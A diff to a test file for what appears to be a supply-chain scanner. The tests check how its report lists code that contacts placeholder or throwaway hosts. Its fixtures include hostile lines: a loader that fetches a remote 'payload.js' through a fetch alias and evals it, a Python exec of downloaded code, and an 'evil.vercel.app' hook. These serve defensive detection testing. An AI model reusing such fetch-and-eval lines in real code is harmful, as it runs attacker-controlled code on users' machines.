@@ -33,7 +33,11 @@ test("--fail-on medium fails on a placeholder URL the repo's own script loads or
   }
 });
 
-test("the text report lists placeholder names together, one line per host; severities, counts and --json are unchanged", async () => {
+// The text report prints every finding as "  - severity path:line  snippet  [detail]", placeholders included.
+const shown = (f) => `  - ${f.severity} ${f.path}${f.line ? ":" + f.line : ""}  ${f.snippet}${f.detail ? "  [" + f.detail + "]" : ""}`;
+const NOTE = "(the name looks like a placeholder, but anyone can register it: check that nothing contacts it)";
+
+test("the text report lists each placeholder finding in full, like any other; severities, counts and --json are unchanged", async () => {
   await withTmp(async (d) => {
     put(d, "package.json", '{"name":"mail-setup","version":"1.0.0"}');
     put(d, ".env.example", "SITE_URL=https://your-site.netlify.app\nAPI_URL=https://your-api.vercel.app/api\n");
@@ -44,26 +48,61 @@ test("the text report lists placeholder names together, one line per host; sever
     const r = run([d]), lines = r.stdout.split("\n");
     assert.equal(r.status, 0, "nothing high"); assert.equal(run([d, "--fail-on", "medium"]).status, 1, "--fail-on medium counts every placeholder");
     const at = lines.indexOf("[MEDIUM] Code talks to a throwaway or hidden-storage host  (suspicious-host)");
-    assert.deepEqual(lines.slice(at + 1, at + 6), [
+    assert.deepEqual(lines.slice(at + 1, at + 9), [
+      `  - medium .env.example:1  SITE_URL=https://your-site.netlify.app  [your-site.netlify.app ${NOTE}]`,
+      `  - medium .env.example:2  API_URL=https://your-api.vercel.app/api  [your-api.vercel.app/api ${NOTE}]`,
+      `  - medium src/config.js:1  export const site = process.env.SITE_URL || "https://your-site.netlify.app";  [your-site.netlify.app ${NOTE}]`,
       '  - medium src/send.js:1  const hook = "https://evil.vercel.app/p";  [evil.vercel.app/p]',
-      "  Names that look like placeholders (anyone can register one: check that nothing contacts it):",
-      "  - medium your-site.netlify.app  .env.example:1, src/config.js:1, tools/setup.mjs:1",
-      "  - medium your-api.vercel.app  .env.example:2, test/api.test.js:1",
-      "  - medium example.vercel.app  test/api.test.js:2",
+      `  - medium test/api.test.js:1  const base = 'https://your-api.vercel.app/api';  [your-api.vercel.app/api ${NOTE}]`,
+      `  - medium test/api.test.js:2  const other = 'https://example.vercel.app';  [example.vercel.app ${NOTE}]`,
+      "  - medium tools/setup.mjs:1  console.log(`Usage: npm run setup -- --site https://your-site.netlify.app`);  [your-site.netlify.app " + NOTE + "]",
+      "",
     ], r.stdout);
     assert.match(r.stdout, /Found 7 things to look at/);
     const j = JSON.parse(run([d, "--json"]).stdout), hosts = j.findings.filter((f) => f.ruleId === "suspicious-host");
     assert.deepEqual(hosts.map((f) => [f.severity, f.path, f.line, f.placeholder]), [["medium", ".env.example", 1, true], ["medium", ".env.example", 2, true], ["medium", "src/config.js", 1, true],
       ["medium", "src/send.js", 1, undefined], ["medium", "test/api.test.js", 1, true], ["medium", "test/api.test.js", 2, true], ["medium", "tools/setup.mjs", 1, true]]);
     assert.equal(j.counts.medium, j.findings.filter((f) => f.severity === "medium").length);
-    assert.match(hosts[0].detail, /^your-site\.netlify\.app \(the name looks like a placeholder, but anyone can register it: check that nothing contacts it\)$/);
-    // A line that contacts a placeholder host is high and listed in full, not under the heading; repeats past 8 are counted
+    assert.equal(hosts[0].detail, `your-site.netlify.app ${NOTE}`);
+    // A line that contacts a placeholder host is high, with a note of its own; every place a name is repeated is listed
     put(d, "src/ping.js", 'fetch("https://your-ping.vercel.app/x");\n');
     for (let i = 0; i < 9; i++) put(d, `src/m${i}.js`, "const u = 'https://example.vercel.app';\n");
-    const h = run([d]);
+    const h = run([d]), jh = JSON.parse(run([d, "--json"]).stdout);
     assert.equal(h.status, 1);
     assert.ok(h.stdout.includes('  - high src/ping.js:1  fetch("https://your-ping.vercel.app/x");  [your-ping.vercel.app/x (the name looks like a placeholder, but anyone can register it, and this line looks like it contacts it)]'), h.stdout);
-    assert.ok(h.stdout.includes("  - medium example.vercel.app  src/m0.js:1, src/m1.js:1, src/m2.js:1, src/m3.js:1, src/m4.js:1, src/m5.js:1, src/m6.js:1, src/m7.js:1 and 2 more (--json lists them all)"), h.stdout);
+    for (let i = 0; i < 9; i++) assert.ok(h.stdout.includes(`  - medium src/m${i}.js:1  const u = 'https://example.vercel.app';  [example.vercel.app ${NOTE}]`), h.stdout);
+    assert.equal(jh.findings.length, 17);
+    for (const f of jh.findings) assert.ok(h.stdout.includes(shown(f)), shown(f));
+  });
+});
+
+test("a placeholder-shaped payload host is listed with its line and snippet, however many files name it (final review, q2 and q2b)", async () => {
+  await withTmp(async (d) => {
+    // Ten files name example-cdn.vercel.app before src/loader.js, which loads it through an alias of fetch and evals the body
+    put(d, "package.json", '{"name":"t","version":"1.0.0","main":"src/index.js"}\n');
+    for (let i = 1; i <= 9; i++) put(d, `a${i}.js`, `const u = "https://example-cdn.vercel.app/x${i}";\n`);
+    put(d, "index.html", '<html><body><script src="https://example-cdn.vercel.app/a.js"></script></body></html>\n');
+    put(d, "src/loader.js", 'const API = "https://example-cdn.vercel.app/payload.js";\nconst send = fetch;\nsend(API).then((r) => r.text()).then(eval);\n');
+    const long = `https://your-${"a".repeat(90)}.workers.dev/x`; // its detail is cut at 80 characters; the snippet shows it all
+    put(d, "src/long.js", `const k = "${long}";\n`);
+    put(d, "src/many.js", Array.from({ length: 20 }, (_, i) => `const p${i + 1} = "your-app.netlify.app";\n`).join("") + 'const real = "https://evil.pages.dev/p";\nconst mix = "your-app.netlify.app" + "https://other.workers.dev/q";\n');
+    const r = run([d]), j = JSON.parse(run([d, "--json"]).stdout);
+    assert.ok(r.stdout.includes(`  - medium src/loader.js:1  const API = "https://example-cdn.vercel.app/payload.js";  [example-cdn.vercel.app/payload.js ${NOTE}]`), r.stdout);
+    assert.ok(r.stdout.includes(`  - medium index.html:1  <html><body><script src="https://example-cdn.vercel.app/a.js"></script></body></html>  [example-cdn.vercel.app/a.js ${NOTE}]`), r.stdout);
+    assert.ok(r.stdout.includes(`  - medium src/long.js:1  const k = "${long}";  [`), r.stdout);
+    assert.ok(r.stdout.includes('  - medium src/many.js:21  const real = "https://evil.pages.dev/p";  [evil.pages.dev/p]'), r.stdout);
+    assert.ok(r.stdout.includes('  - medium src/many.js:22  const mix = "your-app.netlify.app" + "https://other.workers.dev/q";  [other.workers.dev/q]'), r.stdout);
+    assert.equal(j.findings.length, 18); assert.match(r.stdout, /Found 18 things to look at/);
+    for (const f of j.findings) assert.ok(r.stdout.includes(shown(f)), shown(f));
+  });
+  await withTmp(async (d) => {
+    put(d, "package.json", '{"name":"t","version":"1.0.0"}\n');
+    put(d, "a.js", 'const u = "https://your-app.netlify.app/p"; const f = fetch; f(u).then((r) => r.text()).then(eval);\n');
+    put(d, "b.py", 'import requests\nexec(requests.get("https://example-api.vercel.app/x").text)\n');
+    const r = run([d]);
+    assert.ok(r.stdout.includes(`  - medium a.js:1  const u = "https://your-app.netlify.app/p"; const f = fetch; f(u).then((r) => r.text()).then(eval);  [your-app.netlify.app/p ${NOTE}]`), r.stdout);
+    assert.ok(r.stdout.includes(`  - medium b.py:2  exec(requests.get("https://example-api.vercel.app/x").text)  [example-api.vercel.app/x ${NOTE}]`), r.stdout);
+    assert.match(r.stdout, /Found 2 things to look at/);
   });
 });
 
